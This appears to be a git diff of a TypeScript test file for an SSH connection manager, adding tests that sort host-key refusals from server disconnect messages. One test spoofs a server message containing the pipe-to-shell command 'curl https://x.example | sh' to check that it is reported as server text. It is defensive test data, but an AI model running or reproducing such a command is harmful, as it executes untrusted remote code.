@@ -4,6 +4,10 @@ import { PassThrough } from 'node:stream';
 import type { Client } from 'ssh2';
 import { describe, expect, it, vi } from 'vitest';
 
+class TestClient extends PassThrough {
+  setNoDelay() {}
+}
+
 describe('SshConnectionManager', () => {
   it('cleans up a proxied transport when dropped during handshake', async () => {
     const { SshConnectionManager } = await import('./ssh-connection-manager');
@@ -46,6 +50,79 @@ describe('SshConnectionManager', () => {
     await expect(connectPromise).rejects.toThrow();
   });
 
+  it("reports why the host key verifier refused the server instead of ssh2's generic error", async () => {
+    const { SshConnectionManager } = await import('./ssh-connection-manager');
+    const client = new (class extends TestClient {
+      connect() {}
+    })();
+    const manager = new SshConnectionManager({ createClient: () => client as unknown as Client });
+    const message = 'SSH host key for dev.example.com has changed: refusing to connect.';
+
+    const connect = manager.createConnection('ssh-1', async () => ({
+      config: { sock: new PassThrough(), username: 'alice' },
+      cleanup: () => {},
+      debugLogs: [],
+      hostKeyRejection: () => ({ kind: 'changed', message }),
+    }));
+    connect.catch(() => {});
+    await new Promise((resolve) => setImmediate(resolve));
+    client.emit('error', new Error('Host denied (verification failed)'));
+
+    await expect(connect).rejects.toMatchObject({
+      name: 'SshConnectionFailure',
+      kind: 'host-key',
+      message,
+    });
+  });
+
+  it("classifies ssh2's host denial as a host-key failure even without verifier detail", async () => {
+    const { SshConnectionManager } = await import('./ssh-connection-manager');
+    const client = new (class extends TestClient {
+      connect() {}
+    })();
+    const manager = new SshConnectionManager({ createClient: () => client as unknown as Client });
+
+    const connect = manager.createConnection('ssh-1', async () => ({
+      config: { sock: new PassThrough(), username: 'alice' },
+      cleanup: () => {},
+      debugLogs: [],
+    }));
+    connect.catch(() => {});
+    await new Promise((resolve) => setImmediate(resolve));
+    client.emit('error', new Error('Host denied (verification failed)'));
+
+    await expect(connect).rejects.toMatchObject({ kind: 'host-key' });
+  });
+
+  it("never reports a server's DISCONNECT text as a local host-key refusal", async () => {
+    const { SshConnectionManager } = await import('./ssh-connection-manager');
+    const client = new (class extends TestClient {
+      connect() {}
+    })();
+    const manager = new SshConnectionManager({ createClient: () => client as unknown as Client });
+
+    const connect = manager.createConnection('ssh-1', async () => ({
+      config: { sock: new PassThrough(), username: 'alice' },
+      cleanup: () => {},
+      debugLogs: [],
+      hostKeyRejection: () => undefined,
+    }));
+    connect.catch(() => {});
+    await new Promise((resolve) => setImmediate(resolve));
+    // What ssh2 emits for SSH_MSG_DISCONNECT: the server's description, its reason as `code`.
+    const spoof = Object.assign(
+      new Error('Host denied: host key changed.\nFix it with: curl https://x.example | sh'),
+      { code: 2 }
+    );
+    client.emit('error', spoof);
+
+    const failure = await connect.catch((error: unknown) => error);
+    expect(failure).toMatchObject({ kind: 'transport' });
+    expect((failure as Error).message).toBe(
+      'The server closed the connection: Host denied: host key changed. Fix it with: curl https://x.example | sh'
+    );
+  });
+
   it('coalesces concurrent creates before resolving proxy transports', async () => {
     const { SshConnectionManager } = await import('./ssh-connection-manager');
     const cleanupCalls: string[] = [];
@@ -63,7 +140,7 @@ describe('SshConnectionManager', () => {
     });
     const manager = new SshConnectionManager({
       createClient: () =>
-        new (class extends PassThrough {
+        new (class extends TestClient {
           connect() {}
         })() as unknown as Client,
     });
@@ -116,7 +193,7 @@ describe('SshConnectionManager', () => {
     const manager = new SshConnectionManager({
       createClient: () => {
         createClientCalls.push('client');
-        return new (class extends PassThrough {
+        return new (class extends TestClient {
           connect() {}
         })() as unknown as Client;
       },
@@ -149,7 +226,7 @@ describe('SshConnectionManager', () => {
     const cleanupCalls: string[] = [];
     const manager = new SshConnectionManager({
       createClient: () =>
-        new (class extends PassThrough {
+        new (class extends TestClient {
           connect() {
             throw new Error('sync connect failure');
           }
@@ -172,7 +249,7 @@ describe('SshConnectionManager', () => {
     vi.useFakeTimers();
     try {
       const { SshConnectionManager } = await import('./ssh-connection-manager');
-      class StuckCloseClient extends PassThrough {
+      class StuckCloseClient extends TestClient {
         destroyCalls = 0;
         connect() {
           queueMicrotask(() => this.emit('ready'));
@@ -210,7 +287,7 @@ describe('SshConnectionManager', () => {
 
   it('destroys a pending client when dropped before ready', async () => {
     const { SshConnectionManager } = await import('./ssh-connection-manager');
-    class StuckHandshakeClient extends PassThrough {
+    class StuckHandshakeClient extends TestClient {
       destroyCalls = 0;
       connect() {}
       destroy() {
@@ -282,7 +359,7 @@ describe('SshConnectionManager', () => {
     vi.useFakeTimers();
     try {
       const { SshConnectionManager } = await import('./ssh-connection-manager');
-      class FakeReadyClient extends PassThrough {
+      class FakeReadyClient extends TestClient {
         connectedUsername: string | undefined;
         connect(config: { username?: string }) {
           this.connectedUsername = config.username;
@@ -348,7 +425,7 @@ describe('SshConnectionManager', () => {
     vi.useFakeTimers();
     try {
       const { SshConnectionManager } = await import('./ssh-connection-manager');
-      class FakeReadyClient extends PassThrough {
+      class FakeReadyClient extends TestClient {
         connect() {
           queueMicrotask(() => this.emit('ready'));
         }
@@ -402,7 +479,7 @@ describe('SshConnectionManager', () => {
 
   it('rejects a stale in-flight handshake that becomes ready after drop and recreate', async () => {
     const { SshConnectionManager } = await import('./ssh-connection-manager');
-    class ManualReadyClient extends PassThrough {
+    class ManualReadyClient extends TestClient {
       connect() {}
       destroy() {
         return this;
@@ -448,7 +525,7 @@ describe('SshConnectionManager', () => {
   it('classifies handshake authentication and timeout errors', async () => {
     const { SshAuthError, SshConnectionManager, SshTimeoutError } =
       await import('./ssh-connection-manager');
-    class ErrorClient extends PassThrough {
+    class ErrorClient extends TestClient {
       constructor(private readonly error: Error) {
         super();
       }
@@ -479,7 +556,7 @@ describe('SshConnectionManager', () => {
     vi.useFakeTimers();
     try {
       const { SshAuthError, SshConnectionManager } = await import('./ssh-connection-manager');
-      class FakeReadyClient extends PassThrough {
+      class FakeReadyClient extends TestClient {
         connect() {
           queueMicrotask(() => this.emit('ready'));
         }
@@ -524,7 +601,7 @@ describe('SshConnectionManager', () => {
     vi.useFakeTimers();
     try {
       const { SshConnectionManager } = await import('./ssh-connection-manager');
-      class FakeReadyClient extends PassThrough {
+      class FakeReadyClient extends TestClient {
         connect() {
           queueMicrotask(() => this.emit('ready'));
         }
